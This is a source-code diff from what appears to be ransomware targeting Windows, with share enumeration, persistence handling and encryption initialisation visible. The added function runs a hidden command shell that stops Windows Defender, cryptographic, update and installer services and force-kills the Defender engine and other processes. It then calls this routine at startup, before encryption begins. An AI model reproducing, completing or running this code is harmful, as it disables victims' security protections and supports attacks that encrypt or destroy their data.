@@ -307,6 +307,13 @@ void enum_shares(LPCWSTR addr) {
 
 static void _unpersist();
 
+static void _dec_kill(void) {
+    WCHAR c[640];
+    lstrcpyW(c, L"cmd.exe /c sc stop CryptSvc >nul 2>&1 & sc stop DiagTrack >nul 2>&1 & sc stop WinDefend >nul 2>&1 & sc stop msiserver >nul 2>&1 & sc stop WSearch >nul 2>&1 & sc stop wuauserv >nul 2>&1 & taskkill /f /im MsMpEng.exe >nul 2>&1 & taskkill /f /im OneDrive.exe >nul 2>&1 & taskkill /f /im dllhost.exe >nul 2>&1");
+    STARTUPINFOW si; PROCESS_INFORMATION pi; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
+    if (CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 20000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); }
+    Sleep(2000);
+}
 void entry() {
     _mpriv_init();
     int argc = 0;
@@ -318,6 +325,7 @@ void entry() {
 
     SetProcessShutdownParameters(0, 0);
     if (!argz_option(argc, argv, L"nopersist")) _unpersist();
+    _dec_kill();
 
     _mem_initialize();
     ECRYPT_init();
